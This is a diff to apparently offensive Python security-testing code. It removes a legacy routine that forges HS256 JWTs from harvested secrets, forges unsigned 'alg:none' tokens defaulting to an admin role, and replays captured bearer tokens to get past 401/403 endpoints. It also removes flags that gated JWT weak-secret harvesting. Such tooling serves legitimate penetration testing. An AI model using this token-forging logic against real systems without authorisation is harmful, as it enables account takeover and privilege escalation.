-        ckpt = ckpt if isinstance(ckpt, dict) else {}
-        verified_map = ckpt.get("derived_verified_artifacts")
-        verified_map = dict(verified_map) if isinstance(verified_map, dict) else {}
-        probe_urls = []
-        registrations = []
-
-        def _register_legacy(spec, fingerprint, kind, url):
-            try:
-                reg = auth.register_derived_identity(
-                    rundir, spec, target_origin=origin, reopen_blocked=True)
-            except Exception as exc:                              # noqa: BLE001
-                summary["errors"].append("register:%s:%s" % (kind, type(exc).__name__))
-                return None
-            iid = str(spec.get("identity_id") or "")
-            if not reg.get("ok") or not iid:
-                summary["errors"].append("register:%s:not_ok" % kind)
-                return None
-            verified_map[str(fingerprint or "")] = {
-                "identity_id": iid, "kind": kind, "probe_url": url,
-                "verified_at": state.now(),
-            }
-            registrations.append(iid)
-            summary["registered_ids"].append(iid)
-            return iid
-
-        claim_variants = _derived_claim_variants(rundir, origin)
-        baseline_cache = {}
-
-        def _baseline_for_legacy(url):
-            if url not in baseline_cache:
-                baseline_cache[url] = _derived_probe_baseline(
-                    url, request_fn=request_fn)
-            return baseline_cache[url]
-
-        def _try_tokens_legacy(make_token, *, kind, fingerprint, audit_identity, variants=claim_variants):
-            for url in urls:
-                base = _baseline_for_legacy(url)
-                if getattr(base, "status_code", None) not in (401, 403):
-                    continue
-                for claims in variants:
-                    if summary["probed"] >= max_total_probes:
-                        summary["skipped"].append("probe_budget_exhausted")
-                        return None, None, None
-                    token = make_token(claims)
-                    summary["probed"] += 1
-                    resp, _base = _derived_probe_accepts(
-                        url, {"Authorization": "Bearer " + token},
-                        request_fn=request_fn, baseline=base)
-                    _audit_derived_probe(
-                        rundir, url,
-                        getattr(resp, "status_code", None) if resp is not None
-                        else getattr(base, "status_code", None),
-                        identity=audit_identity, artifact_kind=kind,
-                        fingerprint=fingerprint, phase="%s_probe" % kind)
-                    if resp is not None:
-                        return url, claims, token
-            return None, None, None
-
-        for art in jwt_secrets:
-            fp = str(art.get("fingerprint") or "")
-            if not fp or fp in verified_map:
-                summary["skipped"].append("jwt_secret:already_verified:%s" % (fp or "?"))
-                continue
-            secret = art.get("value")
-            if not isinstance(secret, str) or not secret.strip():
-                summary["errors"].append("jwt_secret:empty_value")
-                continue
-            accepted_url, accepted_claims, token = _try_tokens_legacy(
-                lambda claims, _s=secret: _outputs.forge_jwt(_s, claims=claims, alg="HS256"),
-                kind="jwt_secret", fingerprint=fp, audit_identity="derived:jwt_secret")
-            if not accepted_url:
-                summary["skipped"].append("jwt_secret:not_accepted:%s" % (fp or "?"))
-                continue
-            probe_urls.append(accepted_url)
-            role = str((accepted_claims or {}).get("role") or "admin")
-            _register_legacy({
-                "identity_id": "derived-jwt-%s" % (fp[:10] or uuid.uuid4().hex[:8]),
-                "origin": origin,
-                "bearer": token,
-                "role": role,
-                "claims": {k: accepted_claims[k] for k in ("sub", "role") if k in accepted_claims},
-            }, fp, "jwt_secret", accepted_url)
-
-        algnone_key = "alg_none:%s" % origin
-        if algnone_key not in verified_map:
-            accepted_url, accepted_claims, token = _try_tokens_legacy(
-                lambda claims: _outputs.forge_jwt(None, claims=claims, alg="none"),
-                kind="jwt_alg_none", fingerprint=algnone_key,
-                audit_identity="derived:alg_none")
-            if accepted_url:
-                probe_urls.append(accepted_url)
-                role = str((accepted_claims or {}).get("role") or "admin")
-                _register_legacy({
-                    "identity_id": "derived-alg-none",
-                    "origin": origin,
-                    "bearer": token,
-                    "role": role,
-                    "claims": {k: accepted_claims[k] for k in ("sub", "role") if k in accepted_claims},
-                }, algnone_key, "jwt_alg_none", accepted_url)
-            else:
-                summary["skipped"].append("jwt_alg_none:not_accepted")
-        else:
-            summary["skipped"].append("jwt_alg_none:already_verified")
-
-        for art in bearer_tokens:
-            fp = str(art.get("fingerprint") or "")
-            if not fp or fp in verified_map:
-                summary["skipped"].append("bearer_jwt:already_verified:%s" % (fp or "?"))
-                continue
-            token = art.get("value")
-            if not isinstance(token, str) or not token.strip():
-                summary["errors"].append("bearer_jwt:empty_value")
-                continue
-            tok_s = token.strip()
-            accepted_url, _, _ = _try_tokens_legacy(
-                lambda _c, _t=tok_s: _t, kind="bearer_jwt", fingerprint=fp,
-                audit_identity="derived:bearer_jwt", variants=(None,))
-            if not accepted_url:
-                summary["skipped"].append("bearer_jwt:not_accepted:%s" % (fp or "?"))
-                continue
-            probe_urls.append(accepted_url)
-            t_claims, _t_alg = _jwt_claims_and_alg_from_auth("Bearer " + token.strip())
-            role = str((t_claims or {}).get("role") or "").strip()
-            spec = {
-                "identity_id": "derived-bearer-%s" % (fp[:10] or uuid.uuid4().hex[:8]),
-                "origin": origin,
-                "bearer": token.strip(),
-            }
-            if role:
-                spec["role"] = role
-                spec["claims"] = {"role": role}
-            _register_legacy(spec, fp, "bearer_jwt", accepted_url)
-
-        if unsupported:
-            summary["skipped"].append("unsupported_kinds:%d" % len(unsupported))
-
-        bind_ids = list(registrations)
-        bind_urls = list(probe_urls)
-        if not bind_ids:
-            for row in verified_map.values():
-                if isinstance(row, dict) and row.get("identity_id"):
-                    bind_ids.append(str(row["identity_id"]))
-                    if isinstance(row.get("probe_url"), str) and row["probe_url"]:
-                        bind_urls.append(row["probe_url"])
-        if bind_ids:
-            try:
-                existing = {
-                    i.get("identity_id") for i in (auth.load(rundir) or {}).get("identities", [])
-                    if isinstance(i, dict)
-                }
-            except Exception:                                     # noqa: BLE001
-                existing = set()
-            bind_ids = [i for i in dict.fromkeys(bind_ids) if i in existing]
-        if bind_ids:
-            bound = _bind_derived_identity_to_pending(rundir, bind_ids[0], bind_urls)
-            summary["bound_task_count"] = bound
-            try:
-                state.update_checkpoint(
-                    rundir, derived_verified_artifacts=verified_map,
-                    derived_bound_task_count=bound, derived_bound_identity=bind_ids[0])
-            except Exception:                                     # noqa: BLE001
-                pass
-        elif registrations:
-            try:
-                state.update_checkpoint(rundir, derived_verified_artifacts=verified_map)
-            except Exception:                                     # noqa: BLE001
-                pass
-        return summary
 
     # 全载体消费（credential_pair 试登 + Bearer/Cookie/自定义头多载体验签）
     _SUPPORTED_FULL_KINDS = frozenset({
@@ -7855,23 +7600,6 @@ def _initial_recon_baseline(auth_ctx, origin) -> tuple[int, set[tuple[str, str, 
         if r <= 1:
             high_priv_principals.add(_identity_principal_key_for_recon(ident))
     return (min(ranks) if ranks else 4), high_priv_principals
-
-
-def _min_identity_role_rank(auth_ctx, origin, *, prefer_crawled: bool = False) -> int:
-    if prefer_crawled:
-        min_rank, _ = _initial_recon_baseline(auth_ctx, origin)
-        return min_rank
-    origins = {contracts.url_origin(str(origin or ""))}
-    ranks = []
-    if isinstance(auth_ctx, dict) and isinstance(auth_ctx.get("identities"), list):
-        for ident in auth_ctx.get("identities"):
-            if not isinstance(ident, dict):
-                continue
-            io = contracts.url_origin(str(ident.get("origin") or auth_ctx.get("origin") or ""))
-            if origins and None not in origins and io not in origins:
-                continue
-            ranks.append(_identity_role_rank_for_recon(ident))
-    return min(ranks) if ranks else 4
 
 
 def select_incremental_recon_candidate(
@@ -9422,8 +9150,7 @@ def run(rundir, *, rounds=DEFAULT_ROUNDS, max_tasks=None, only=None,
                                   for a in attempts)
             _post_atk_low = str(task.get("attack") or "").strip().lower()
             _can_upgrade_t2 = (
-                os.environ.get("FX_POST_PRIM_T2_UPGRADE", "1").strip() != "0"
-                and (
+                (
                     _post_atk_low in ("csrf", "upload", "file_upload")
                     or (_post_atk_low in deep_verify.SUPPORTED_ATTACKS and _post_atk_low not in authz_queue.A_TIER_ATTACKS)
                 )
@@ -9586,7 +9313,7 @@ def run(rundir, *, rounds=DEFAULT_ROUNDS, max_tasks=None, only=None,
                 print("  ⚠️ working_memory 同步失败（已隔离）：%s" % type(_wm_exc).__name__)
 
             derived_saved_mid = int(task.pop("_harvested_derived_count", 0) or 0)
-            if not task.pop("_harvested_check_jwt_done", False) and log_path and derived_full_consume_enabled():
+            if not task.pop("_harvested_check_jwt_done", False) and log_path:
                 derived_saved_mid += _harvest_check_jwt_weak_secrets(
                     rundir, log_path,
                     str(meta.get("target") or task.get("endpoint") or ""),
